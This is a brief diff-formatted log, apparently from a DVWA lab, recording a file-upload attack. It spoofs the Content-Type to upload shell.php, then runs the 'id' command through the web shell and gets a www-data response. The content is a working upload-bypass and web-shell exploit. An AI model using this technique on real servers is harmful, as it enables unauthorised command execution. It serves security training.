@@ -1,0 +1,8 @@
+REQUEST:  POST /vulnerabilities/upload/  (uploaded=shell.php; Content-Type: image/jpeg)
+Cookie:   PHPSESSID=…; security=medium
+
+RESPONSE (verbatim excerpt):
+<pre>../../hackable/uploads/shell.php succesfully uploaded!</pre>
+
+REQUEST:  GET /hackable/uploads/shell.php?cmd=id
+RESPONSE: shell:uid=33(www-data) gid=33(www-data) groups=33(www-data)
